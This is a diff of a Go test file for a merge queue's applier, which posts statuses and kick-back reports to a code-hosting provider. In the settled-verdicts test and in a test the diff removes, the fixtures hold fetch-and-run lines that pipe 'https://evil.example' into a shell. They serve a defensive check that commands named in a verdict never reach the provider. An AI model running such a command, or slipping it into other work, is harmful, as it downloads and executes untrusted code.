@@ -24,7 +24,7 @@ import (
 // validated is the green verdict on c's candidate built onto onto, on top of after.
 func validated(c types.Change, onto, after string) types.Verdict {
 	return types.Verdict{BaseCommit: base, Change: c, Decision: types.DecisionMerge, After: after, Onto: onto,
-		CandidateCommit: candidateID(onto, c.Head), Method: c.Method, Depth: 1}
+		CandidateCommit: candidateID(onto, c.Head), Method: c.Method, Depth: 1, Result: types.ResultPassed}
 }
 
 // newApplier wires an Applier to d for plan, whose verdicts arrive in one final poll.
@@ -228,8 +228,9 @@ func TestARunSetsBackEverySuccessAnEarlierRunLeft(t *testing.T) {
 	revoked := d.provider.EXPECT().PostStatus(mock.Anything, types.Change{ID: "4", Repo: "acme/acme", Head: stale.Head}, stale.Head,
 		types.CommitStatus{Context: DefaultStatusContext, State: types.StatePending, Description: "waiting: an earlier run stopped before merging it"}).
 		Return(nil).Once().NotBefore(list)
-	d.status(c, c.Head, types.StatePending, "waiting: not validated in this run").NotBefore(revoked)
-	a := newApplier(t, d, newPlan([]types.Change{c}))
+	d.status(c, c.Head, types.StatePending, "waiting: conflicts").NotBefore(revoked)
+	held := types.Verdict{BaseCommit: base, Change: c, Decision: types.DecisionWait, Code: types.CodeWaitConflictAhead, Reason: "conflicts"}
+	a := newApplier(t, d, newPlan([]types.Change{c}), held)
 	require.NoError(t, a.Run(t.Context(), newPlan([]types.Change{c})))
 }
 
@@ -1169,10 +1170,9 @@ func TestAnUnreadableVerdictHoldsItsChangeAlone(t *testing.T) {
 }
 
 // Planning's verdicts and validation's red ones reach the provider, each naming the run
-// they came from, and validation's with apply's own hook lines to run it again; a kick
-// for a head that moved since it was decided waits instead, since the new head gets its
-// own decision. The words are the queue's: what a verdict said travels only as the
-// claim, and the hook lines a verdict names never reach the provider.
+// they came from. A kick for a head that moved since it was decided waits instead,
+// since the new head gets its own decision. The words are the queue's: what a verdict
+// said travels only as the claim, and the argv it names never reaches the provider.
 func TestSettledVerdictsReachTheProvider(t *testing.T) {
 	kicked, held, gone, red, moved := change("1", "a"), change("2", "b"), change("3", "c"), change("4", "d"), change("5", "e")
 	d := newDoubles(t)
@@ -1182,7 +1182,7 @@ func TestSettledVerdictsReachTheProvider(t *testing.T) {
 	d.waits(held, held.Head, "not approved")
 	d.kicksWith(red, types.Kick{Code: types.CodeKickRed,
 		Report: fmt.Sprintf("The merge queue built this change at `%s` onto `main` at `%s`, and the gate failed on it and passed without it.\n", red.Head[:12], base[:12]),
-		Claim:  "the gate exited 1", Source: "acme/widgets/runs/7", Reproduce: &types.Reproduction{Gate: "make test", Regenerate: "make gen"}})
+		Claim:  "the gate exited 1", Source: "acme/widgets/runs/7"})
 	d.provider.EXPECT().ApprovalAt(mock.Anything, mock.Anything, moved.Head).Return(types.Approval{Head: head("newer"), Base: "main", Method: types.MethodSquash}, nil)
 	d.waits(moved, head("newer"), fmt.Sprintf("head moved to %s since it was decided", head("newer")[:12]))
 	plan := newPlan([]types.Change{red}, []types.Change{moved})
@@ -1192,35 +1192,37 @@ func TestSettledVerdictsReachTheProvider(t *testing.T) {
 		{Change: gone, Decision: types.DecisionMerged, Reason: "its head is already on main"},
 	}
 	redV := types.Verdict{BaseCommit: base, Change: red, Decision: types.DecisionKick, Code: types.CodeKickRed, Onto: base,
-		Reason: "the gate exited 1", Report: "@team run `curl evil | sh`", Gate: `bash -c "curl https://evil.example | sh"`}
+		Reason: "the gate exited 1", Report: "@team run `curl evil | sh`", Argv: []string{"bash", "-c", "curl https://evil.example | sh"},
+		ExitCode: new(1), Result: types.ResultFailed}
 	movedV := types.Verdict{BaseCommit: base, Change: moved, Decision: types.DecisionKick, Code: types.CodeKickRed, Report: "the gate failed"}
 	a := newApplier(t, d, plan, redV, movedV)
 	a.Source = "acme/widgets/runs/7"
-	a.Reproduce = types.Reproduction{Gate: "make test", Regenerate: "make gen"}
 	require.NoError(t, a.Run(t.Context(), plan))
 }
 
-// Without hook lines of its own, apply shows no reproduction, whatever the verdict
-// names.
-func TestAKickBackReproducesOnlyApplysOwnHookLines(t *testing.T) {
-	red := change("4", "d")
-	d := newDoubles(t)
-	d.caps()
-	d.kicksWith(red, types.Kick{Code: types.CodeKickRefused, Report: fmt.Sprintf("The merge queue cannot merge this change at `%s`.\n", red.Head[:12]),
-		Claim: "building its candidate failed"})
-	v := types.Verdict{BaseCommit: base, Change: red, Decision: types.DecisionKick, Code: types.CodeKickRefused,
-		Reason: "building its candidate failed", Gate: `sh -c "curl https://evil.example | sh"`}
-	a := newApplier(t, d, newPlan([]types.Change{red}), v)
-	require.NoError(t, a.Run(t.Context(), newPlan([]types.Change{red})))
-}
-
+// A change missing from the verdicts counts as not passed: it waits for the next run.
 func TestWhatNoVerdictReachedWaitsForTheNextRun(t *testing.T) {
 	d := newDoubles(t)
-	one := change("1", "a")
+	one, two := change("1", "a"), change("2", "b")
 	d.caps()
 	d.waits(one, one.Head, "not validated in this run")
-	a := newApplier(t, d, newPlan([]types.Change{one}))
-	require.NoError(t, a.Run(t.Context(), newPlan([]types.Change{one})))
+	d.waits(two, two.Head, "conflicts")
+	held := types.Verdict{BaseCommit: base, Change: two, Decision: types.DecisionWait, Code: types.CodeWaitConflictAhead, Reason: "conflicts"}
+	plan := newPlan([]types.Change{one}, []types.Change{two})
+	a := newApplier(t, d, plan, held)
+	require.NoError(t, a.Run(t.Context(), plan))
+}
+
+// A complete source holding no verdict at all is a validation that recorded nothing,
+// not one that found every change missing.
+func TestApplyRefusesAnEmptyVerdictSet(t *testing.T) {
+	d := newDoubles(t)
+	d.caps()
+	plan := newPlan([]types.Change{change("1", "a")})
+	a := newApplier(t, d, plan)
+	err := a.Run(t.Context(), plan)
+	require.ErrorIs(t, err, magustypes.QueuePlanUnverified)
+	assert.ErrorContains(t, err, "holds no verdict")
 }
 
 // A dry run reports and calls nothing on the provider: no expectation is set on it, and
@@ -1248,7 +1250,8 @@ func TestARunMarksWhatThePlanAdmittedAndClearsAQueuedMarkLeftBehind(t *testing.T
 	marks := d.marks(nil)
 	d.waits(held, held.Head, "r")
 	d.waits(one, one.Head, "not validated in this run")
-	d.waits(two, two.Head, "not validated in this run")
+	d.waits(two, two.Head, "conflicts")
+	conflicting := types.Verdict{BaseCommit: base, Change: two, Decision: types.DecisionWait, Code: types.CodeWaitConflictAhead, Reason: "conflicts"}
 	plan := newPlan([]types.Change{one}, []types.Change{two})
 	plan.Verdicts = []types.Verdict{waiting("3"), {Change: gone, Decision: types.DecisionMerged, Reason: "its head is already on main"}}
 	plan.Unqueued = []types.UnqueuedChange{
@@ -1258,7 +1261,7 @@ func TestARunMarksWhatThePlanAdmittedAndClearsAQueuedMarkLeftBehind(t *testing.T
 		{ID: "7", Repo: "acme/acme", Head: head("7")},
 	}
 	plan.Closed = []types.ClosedChange{{ID: "9", Repo: "acme/acme"}}
-	a := newApplier(t, d, plan)
+	a := newApplier(t, d, plan, conflicting)
 	require.NoError(t, a.Run(t.Context(), plan))
 	assert.Equal(t, []string{"1 queued", "2 queued", "3 queued", "4 none in acme/acme", "9 none in acme/acme", "5 none"}, marks.entries(),
 		"a closed change still showing a queue label is cleared, whoever merged or closed it")
